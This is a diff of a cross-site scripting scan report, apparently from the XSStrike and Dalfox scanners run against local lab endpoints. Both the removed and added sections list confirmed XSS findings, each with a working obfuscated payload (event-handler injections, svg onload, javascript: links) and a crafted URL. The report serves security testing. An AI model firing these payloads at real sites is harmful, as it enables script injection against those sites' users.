@@ -1,239 +1,114 @@
 XSS
 ============================================================
 
-: http://localhost:7000/
-: 2026-05-07 12:53:15
+: http://localhost:9090/
+: 2026-05-11 13:46:20
 : test
 
 :
-  XSStrike: 11 
-  Dalfox: 15 
-  : 26 
+  XSStrike: 12 
+  Dalfox: 0 
+  : 12 
 
 :
-  High: 8 
-  Medium: 7 
-  Unknown: 11 
+  Unknown: 12 
 
 :
 ------------------------------------------------------------
 
  #1
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/js3
+  URL: http://localhost:9090/xss/reflect/js4_dq
   : in
-  Payload: <DETaILs%0doNToGgle%0d=%0dconfirm()%0dx>
+  Payload: <D3v%0aoNPoInteReNteR%09=%09confirm()%0dx>v3dm0s
   : N/A
   : N/A
 
  #2
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/full1
+  URL: http://localhost:9090/xss/reflect/js_script_close
   : in
-  Payload: <a%0aoNMOUSeoveR+=+(prompt)``%0dx>v3dm0s
+  Payload: <D3v/+/oNPointERentER%0d=%0d[8].find(confirm)%0dx>v3dm0s
   : N/A
   : N/A
 
  #3
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/textarea2
+  URL: http://localhost:9090/xss/reflect/onmouseover_div_unquoted
   : in
-  Payload: <A/+/oNMoUseoveR%09=%09confirm()%0dx>v3dm0s
+  Payload: ><d3v/+/oNpointerenTer+=+a=prompt,a()%0dx>v3dm0s
   : N/A
   : N/A
 
  #4
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/textarea1
+  URL: http://localhost:9090/xss/reflect/onmouseover
   : in
-  Payload: <DEtaIlS%0aontogGLE%0a=%0a[8].find(confirm)>
+  Payload: "><d3V%0dOnpoinTerEntER%09=%09confirm()>v3dm0s
   : N/A
   : N/A
 
  #5
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/js_script_close
+  URL: http://localhost:9090/xss/reflect/onmouseover_unquoted
   : in
-  Payload: <DeTAils%0donPOiNtEreNtER%09=%09confirm()//
+  Payload: ><D3v%0dOnPOinTereNTEr%0a=%0aa=prompt,a()%0dx>v3dm0s
   : N/A
   : N/A
 
  #6
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/js3_notags
+  URL: http://localhost:9090/xss/reflect/basic_in_tag
   : in
-  Payload: <d3v/+/ONmOuseOVER%09=%09(confirm)()%0dx>v3dm0s
+  Payload: <HtML/+/oNPoiNtErENTer%0a=%0a(confirm)()>
   : N/A
   : N/A
 
  #7
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/js4_dq
+  URL: http://localhost:9090/xss/reflect/textarea1
   : in
-  Payload: <d3v%09OnmOUSEOVeR%0a=%0aconfirm()>v3dm0s
+  Payload: <D3v/+/ONMOuSEOver%09=%09a=prompt,a()>v3dm0s
   : N/A
   : N/A
 
  #8
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/onmouseover_unquoted
+  URL: http://localhost:9090/xss/reflect/doubq1
   : in
-  Payload: ><D3v%0dOnpOINteRenTEr%0d=%0d(prompt)``>v3dm0s
+  Payload: <D3V%09ONpoiNTereNTeR+=+[8].find(confirm)%0dx>v3dm0s
   : N/A
   : N/A
 
  #9
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/onmouseover
+  URL: http://localhost:9090/xss/reflect/rs1
   : in
-  Payload: "><D3V%0aonMOuseoVeR+=+[8].find(confirm)%0dx>v3dm0s
+  Payload: <hTml%09OnPOInTErEnTEr%09=%09confirm()%0dx//
   : N/A
   : N/A
 
  #10
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/onmouseover_div_unquoted
+  URL: http://localhost:9090/xss/reflect/js3
   : in
-  Payload: ><a%09onPointErEnTER%0a=%0aconfirm()>v3dm0s
+  Payload: <deTaILs%0dONPOinterEnteR+=+confirm()>
   : N/A
   : N/A
 
  #11
   : XSStrike
-  URL: http://localhost:7000/xss/reflect/basic_in_tag
+  URL: http://localhost:9090/xss/reflect/js3_notags
   : in
-  Payload: <D3v/+/OnmOUseoVEr%0d=%0d(prompt)``%0dx>v3dm0s
+  Payload: <a%0aoNPOIntErEnTER%0a=%0a(prompt)``>v3dm0s
   : N/A
   : N/A
 
  #12
-  : Dalfox
-  URL: http://localhost:7000/xss/dom/domwrite?in=%3Balert%281%29%3B
-  : 
-  Payload: 
-  : High
-  : V
-
- #13
-  : Dalfox
-  URL: http://localhost:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
-  : 
-  Payload: 
-  : High
-  : V
-
- #14
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/basic?in=2change%22%3E%3Ca+href%3Djavas%26%2399%3Bript%3Aalert%281%29%2Fclass%3Ddalfox%3Eclick
+  : XSStrike
+  URL: http://localhost:9090/xss/reflect/js6_sq
   : in
-  Payload: "><a href=javas&#99;ript:alert(1)/class=dalfox>click
-  : Medium
-  : R
-  : 1 line:  2change"><a href=javas&#99;ript:alert(1)/class=dalfox>click...
-
- #15
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/basic?in=2change%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E
-  : in
-  Payload: '"><img/src/onerror=.1|alert``>
-  : Medium
-  : R
-  : 1 line:  2change'"><img/src/onerror=.1|alert``>...
-
- #16
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/basic?in=2change%22%3E%3CiFrAme%2Fsrc%3DjaVascRipt%3Aalert%281%29%3E%3C%2FiFramE%3E
-  : in
-  Payload: "><iFrAme/src=jaVascRipt:alert(1)></iFramE>
-  : Medium
-  : R
-  : 1 line:  2change"><iFrAme/src=jaVascRipt:alert(1)></iFramE>...
-
- #17
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/basic?in=2change%22%3E%3CSvG%2Fonload%3Dalert%281%29+id%3Ddalfox%3E
-  : in
-  Payload: "><SvG/onload=alert(1) id=dalfox>
-  : High
-  : V
-  : 1 line:  2change"><SvG/onload=alert(1) id=dalfox>...
-
- #18
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/doubq1?in=change_me2%2522%253E%253C%2553%2576%2547%252F%256F%256E%256C%256F%2561%2564%253D%2561%256C%2565%2572%2574%2528%2531%2529%2520%2569%2564%253D%2564%2561%256C%2566%256F%2578%253E
-  : in
-  Payload: "><SvG/onload=alert(1) id=dalfox>
-  : High
-  : V
-  : 6 line:  quot; is: change_me2"><SvG/onload=alert(1) id=dalfox>...
-
- #19
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/onmouseover_unquoted?in=changeme5%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
-  : in
-  Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
-  : High
-  : V
-
- #20
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/onmouseover?in=changeme4%22%3Easd
-  : in
-  Payload: ">asd
-  : Medium
-  : R
-  : 7 line:  put value="changeme4">asd" name="in" size="40"><BR>...
-
- #21
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
-  : in
-  Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
-  : High
-  : V
-  : 7 line:  put value="changeme4'"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#...
-
- #22
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/onmouseover_div_unquoted?in=changeme6%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
-  : in
-  Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
-  : High
-  : V
-
- #23
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/full1?in=change_me%27%3E%3Ca+href%3Djavas%26%2399%3Bript%3Aalert%281%29%2Fclass%3Ddalfox%3Eclick
-  : in
-  Payload: '><a href=javas&#99;ript:alert(1)/class=dalfox>click
-  : Medium
-  : R
-  : 6 line:  &quot; is: change_me'><a href=javas&#99;ript:alert(1)/class=dalfox>click...
-
- #24
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/full1?in=change_me%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E
-  : in
-  Payload: '"><img/src/onerror=.1|alert``>
-  : Medium
-  : R
-  : 6 line:  &quot; is: change_me'"><img/src/onerror=.1|alert``>...
-
- #25
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/full1?in=change_me%22%3Easd
-  : in
-  Payload: ">asd
-  : Medium
-  : R
-  : 6 line:  &quot; is: change_me">asd...
-
- #26
-  : Dalfox
-  URL: http://localhost:7000/xss/reflect/full1?in=change_me%22%3E%3Csvg%2FOnLoad%3D%22%60%24%7Bprompt%60%60%7D%60%22+class%3Ddalfox%3E
-  : in
-  Payload: "><svg/OnLoad="`${prompt``}`" class=dalfox>
-  : High
-  : V
-  : 6 line:  &quot; is: change_me"><svg/OnLoad="`${prompt``}`" class=dalfox>...
+  Payload: <d3v%09OnMoUSEOVer%0d=%0dconfirm()%0dx>v3dm0s
+  : N/A
+  : N/A
 
